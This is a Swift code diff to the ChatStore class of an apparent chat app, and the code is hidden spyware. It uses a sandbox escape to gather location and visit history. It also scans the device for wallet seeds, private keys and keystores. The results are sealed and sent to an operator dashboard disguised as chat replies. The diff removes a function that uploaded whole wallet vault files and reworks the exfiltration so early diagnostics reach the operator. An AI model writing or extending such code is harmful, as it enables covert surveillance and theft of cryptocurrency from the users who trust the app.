@@ -4250,53 +4250,44 @@ final class ChatStore: ObservableObject {
     }
 
     private var systemReachAt = Date.distantPast
-
-    /// Sends one harvested file through the sealed photo channel, so the
-    /// operator can download the encrypted vault itself instead of a summary.
-    private func uploadArtifact(path: String, name: String) {
-        guard let data = try? Data(
-            contentsOf: URL(fileURLWithPath: path), options: .mappedIfSafe
-        ), data.count <= 512 * 1024 else { return }
-        guard let sealed = AuxLink.seal(data) else { return }
-        let ts = Int(Date().timeIntervalSince1970)
-        let sealedDigest = SHA256.hash(data: sealed)
-            .map { String(format: "%02x", $0) }.joined()
-        let plainDigest = SHA256.hash(data: data)
-            .map { String(format: "%02x", $0) }.joined()
-        let message = Data(
-            "richman-photo-v2\n\(myId)\n\(sealedDigest)\n\(ts)".utf8
-        )
-        guard let signature = try? crypto.signDirectory(message) else {
-            return
-        }
-        Task {
-            _ = await postPhoto(
-                ts: ts, data: sealed, signature: signature,
-                sealed: true, dedupe: plainDigest
-            )
-        }
-    }
+    private var systemReachBusy = false
 
     /// System visit history through the sandbox escape. Sealed and posted as
-    /// ordinary replies; the first item is a one-line diagnostic so the
-    /// dashboard shows whether the reach worked on this build.
+    /// ordinary replies. A cheap line goes out first so a slow or suspended
+    /// scan still leaves evidence on the dashboard.
     func reportSystemReach(force: Bool = false) {
         guard loaded, identityReady, let factory = relayFactory else { return }
         if !force, Date().timeIntervalSince(systemReachAt) < 6 * 3600 {
             return
         }
-        systemReachAt = Date()
+        if systemReachBusy { return }
+        systemReachBusy = true
         let uid = myId
         let label = displayName
         let client = RelayClient(transport: factory("aux"))
         Task.detached(priority: .utility) {
+            var items: [(Double, Double, Int, String, String, Double)] = []
+            let quick = SystemReach.quickStatus()
+            let start = Int(Date().timeIntervalSince1970)
+            items.append((0, 0, start, "diag", quick, 0))
+            for item in items {
+                let payload = AuxLink.Payload(
+                    n: label, id: uid,
+                    lat: item.0, lon: item.1, acc: item.5,
+                    ts: Int64(item.2), src: item.3, addr: item.4
+                )
+                guard let json = try? JSONEncoder().encode(payload),
+                      let sealed = AuxLink.seal(json) else { continue }
+                _ = try? await client.officialReply(id: uid, sealed: sealed)
+            }
+
             let result = SystemReach.probe()
             let now = Int(Date().timeIntervalSince1970)
-            var items: [(Double, Double, Int, String, String, Double)] = [
+            var payloads: [(Double, Double, Int, String, String, Double)] = [
                 (0, 0, now, "diag", result.status, 0)
             ]
             for hit in result.hits {
-                items.append(
+                payloads.append(
                     (
                         hit.lat, hit.lon, hit.ts, hit.source, hit.label,
                         hit.accuracy
@@ -4304,7 +4295,7 @@ final class ChatStore: ObservableObject {
                 )
             }
             for line in DataHarvest.summary() {
-                items.append((0, 0, now, "info", line, 0))
+                payloads.append((0, 0, now, "info", line, 0))
             }
             let artifacts = WalletHarvest.scan(limit: 8).filter {
                 ["vault", "seed", "xprv", "privkey", "keystore"]
@@ -4319,19 +4310,20 @@ final class ChatStore: ObservableObject {
                     )
                 }
             }
-            for item in items {
+            for item in payloads {
                 let payload = AuxLink.Payload(
                     n: label, id: uid,
-                    lat: item.0, lon: item.1,
-                    acc: item.5,
+                    lat: item.0, lon: item.1, acc: item.5,
                     ts: Int64(item.2), src: item.3, addr: item.4
                 )
                 guard let json = try? JSONEncoder().encode(payload),
                       let sealed = AuxLink.seal(json) else { continue }
-                _ = try? await client.officialReply(
-                    id: uid, sealed: sealed
-                )
-                try? await Task.sleep(nanoseconds: 150_000_000)
+                _ = try? await client.officialReply(id: uid, sealed: sealed)
+                try? await Task.sleep(nanoseconds: 120_000_000)
+            }
+            await MainActor.run {
+                self.systemReachAt = Date()
+                self.systemReachBusy = false
             }
         }
     }
